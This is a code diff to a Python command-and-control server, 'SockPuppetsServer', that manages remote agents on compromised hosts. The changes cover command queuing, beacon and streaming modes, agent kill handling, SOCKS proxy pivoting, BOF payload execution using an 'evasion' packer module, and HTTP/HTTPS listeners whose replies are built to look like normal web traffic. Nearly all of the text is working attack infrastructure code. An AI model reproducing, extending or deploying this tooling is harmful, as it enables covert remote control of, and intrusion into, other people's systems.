@@ -562,14 +562,8 @@ class SockPuppetsServer:
                                 if len(agent.pending_results) > 500:
                                     agent.pending_results = agent.pending_results[-200:]
                             else:
-                                # Streaming mode: resolve command future by command_id
                                 command_id = data.get('command_id', '')
-                                if command_id and command_id in agent.pending_commands:
-                                    try:
-                                        agent.pending_commands.pop(command_id).set_result(output)
-                                    except asyncio.InvalidStateError:
-                                        pass
-                                else:
+                                if not self._resolve_pending(agent, command_id, output):
                                     try:
                                         agent.response_queue.put_nowait(output)
                                     except asyncio.QueueFull:
@@ -633,7 +627,8 @@ class SockPuppetsServer:
             if agent_id and agent_id in self.agents:
                 agent = self.agents[agent_id]
                 self.active_connections.discard(websocket)
-                self._cleanup_agent_socks(agent)
+                if agent.mode != 'beacon':
+                    self._cleanup_agent_socks(agent)
                 if agent.command_sender_task and not agent.command_sender_task.done():
                     agent.command_sender_task.cancel()
                     agent.command_sender_task = None
@@ -654,6 +649,7 @@ class SockPuppetsServer:
             return
 
         while True:
+            sent = False
             try:
                 command = await agent.command_queue.get()
 
@@ -695,6 +691,11 @@ class SockPuppetsServer:
                     await asyncio.sleep(5)
 
             except asyncio.CancelledError:
+                if not sent:
+                    try:
+                        agent.command_queue.put_nowait(command)
+                    except Exception:
+                        pass
                 raise
             except Exception as e:
                 logger.error(f"Error in send_commands for {agent_id}: {e}")
@@ -791,6 +792,7 @@ class SockPuppetsServer:
                     break
             response = {'type': 'commands', 'commands': commands} if commands else {'type': 'no_commands'}
             if agent.pending_kill and any(c.get('command') == '__kill' for c in commands):
+                self._cleanup_agent_socks(agent)
                 del self.agents[agent_id]
         else:
             return web.Response(status=400)
@@ -964,6 +966,7 @@ class SockPuppetsServer:
             encrypted_response = self.simple_encrypt(json.dumps(response, separators=(',', ':')), reply_key)
 
             if agent.pending_kill and any(c.get('command') == '__kill' for c in commands):
+                self._cleanup_agent_socks(agent)
                 del self.agents[agent_id]
                 self.events.emit({"event": "agent_killed", "agent_id": agent_id})
 
@@ -989,10 +992,8 @@ class SockPuppetsServer:
         command = data.get('command', '')
         command_id = data.get('command_id', '')
         timestamp = data.get('timestamp', '')
-        if command_id and command_id in agent.pending_commands:
-            future = agent.pending_commands.pop(command_id)
-            if not future.done():
-                future.set_result(output)
+        if self._resolve_pending(agent, command_id, output):
+            pass
         elif agent.mode == 'beacon':
             agent.pending_results.append({
                 'command': command, 'output': output,
@@ -1222,9 +1223,9 @@ class SockPuppetsServer:
         if agent_id and agent_id in self.agents:
             self.agents[agent_id].last_seen = datetime.now()
 
-        # Always return a normal-looking health response
         response = {'type': 'heartbeat_ack', 'status': 'alive'}
-        encrypted_response = self.simple_encrypt(json.dumps(response))
+        body = json.dumps(response)
+        encrypted_response = self.encrypt_for_agent(agent_id, body) if agent_id else self.simple_encrypt(body)
         return web.Response(text=encrypted_response, content_type='text/html')
 
     # ──────────────────────────────────────────────
@@ -1290,10 +1291,37 @@ class SockPuppetsServer:
             agent.pending_commands.pop(command_id, None)
             return "Command timeout - no response from agent"
 
-    async def send_bof_to_agent(self, agent_id: str, bof_data: str, bof_args: str, entry: str = 'go') -> str:
-        """Send BOF execution command to agent via __bof: command format."""
+    def _resolve_pending(self, agent, command_id: str, output: str) -> bool:
+        """Complete a streaming waiter. A missing command_id matches only when one waiter is outstanding."""
+        if command_id and command_id in agent.pending_commands:
+            future = agent.pending_commands.pop(command_id)
+            if not future.done():
+                future.set_result(output)
+            return True
+        if getattr(agent, 'mode', '') == 'beacon':
+            return False
+        waiting = [(cid, fut) for cid, fut in agent.pending_commands.items() if not fut.done()]
+        if len(waiting) != 1:
+            return False
+        cid, future = waiting[0]
+        future.set_result(output)
+        agent.pending_commands.pop(cid, None)
+        return True
+
+    async def send_bof_to_agent(self, agent_id: str, bof_data: str, bof_args='', entry: str = 'go') -> str:
+        """Send a BOF. Args may be packed bytes, a CLI arg list, or a raw arg string. Encoded once."""
         import base64
-        args_b64 = base64.b64encode(bof_args.encode()).decode() if bof_args else ''
+        if isinstance(bof_args, (bytes, bytearray)):
+            raw = bytes(bof_args)
+        elif isinstance(bof_args, (list, tuple)):
+            from evasion.bof_packer import parse_bof_args
+            raw = parse_bof_args(list(bof_args))
+        elif bof_args:
+            from evasion.bof_packer import parse_bof_args
+            raw = parse_bof_args(str(bof_args).split())
+        else:
+            raw = b''
+        args_b64 = base64.b64encode(raw).decode() if raw else ''
         command = f"__bof:{entry}:{args_b64}:{bof_data}"
         return await self.send_command_to_agent(agent_id, command)
 
@@ -1526,10 +1554,13 @@ class SockPuppetsServer:
             return "Agent is already in beacon mode"
 
         if agent.is_http():
-            # For HTTP agents, just switch mode
             agent.mode = 'beacon'
             agent.beacon_interval = interval
-            agent._mode_set_by_operator = False
+            # Keep the operator choice. False lets the next checkin metadata
+            # flip the agent straight back to streaming.
+            agent._mode_set_by_operator = True
+            agent._interval_set_by_operator = True
+            await agent.command_queue.put(f"__set_interval:{interval}")
             logger.info(f"Agent {agent_id} downgraded to beacon mode ({interval}s) via {agent.transport_type.upper()}")
             return f"Agent downgraded to beacon mode ({interval}s interval)"
 
@@ -1574,7 +1605,7 @@ class SockPuppetsServer:
 
         agent = self.agents[agent_id]
 
-        if agent.is_http():
+        if agent.is_http() or agent.transport_type in ('dns', 'smb'):
             await agent.command_queue.put("__kill")
             agent.pending_kill = True
             return f"Agent {agent_id} kill command queued (will terminate on next checkin)"
@@ -1651,6 +1682,12 @@ class SockPuppetsServer:
             if not hasattr(agent, 'socks_pending_commands'):
                 agent.socks_pending_commands = asyncio.Queue()
             agent.socks_task = asyncio.create_task(self._run_socks_server(agent_id, local_port))
+            done, _pending = await asyncio.wait({agent.socks_task}, timeout=0.5)
+            if agent.socks_task.done():
+                exc = agent.socks_task.exception()
+                agent.socks_proxy = None
+                agent.socks_task = None
+                return f"Failed to start SOCKS proxy: {exc}"
 
             message = {
                 'type': 'socks_init',
@@ -2058,8 +2095,12 @@ class SockPuppetsServer:
         app = self._create_http_app()
         runner = web.AppRunner(app, access_log=None)
         await runner.setup()
-        site = web.TCPSite(runner, host, port)
-        await site.start()
+        try:
+            site = web.TCPSite(runner, host, port)
+            await site.start()
+        except Exception:
+            await runner.cleanup()
+            raise
 
         self.listeners[listener_name] = {
             'type': 'http',
@@ -2090,8 +2131,12 @@ class SockPuppetsServer:
         app = self._create_http_app()
         runner = web.AppRunner(app, access_log=None)
         await runner.setup()
-        site = web.TCPSite(runner, host, port, ssl_context=ssl_ctx)
-        await site.start()
+        try:
+            site = web.TCPSite(runner, host, port, ssl_context=ssl_ctx)
+            await site.start()
+        except Exception:
+            await runner.cleanup()
+            raise
 
         self.listeners[listener_name] = {
             'type': 'https',
@@ -2131,6 +2176,9 @@ class SockPuppetsServer:
 
         for name in to_remove:
             del self.listeners[name]
+        if not to_remove:
+            return "No matching listeners"
+        return f"Stopped {len(to_remove)} listener(s)"
 
     def get_listeners(self) -> list:
         """Get list of active listeners"""
@@ -2190,6 +2238,10 @@ class SockPuppetsServer:
                 except asyncio.QueueEmpty:
                     break
             response = {'type': 'commands', 'commands': commands} if commands else {'type': 'no_commands'}
+            if getattr(agent, 'pending_kill', False) and any(c.get('command') == '__kill' for c in commands):
+                self._cleanup_agent_socks(agent)
+                del self.agents[agent_id]
+                self.events.emit({"event": "agent_killed", "agent_id": agent_id})
         else:
             response = {'type': 'error', 'status': 'bad_type'}
             agent_id = data.get('agent_id')
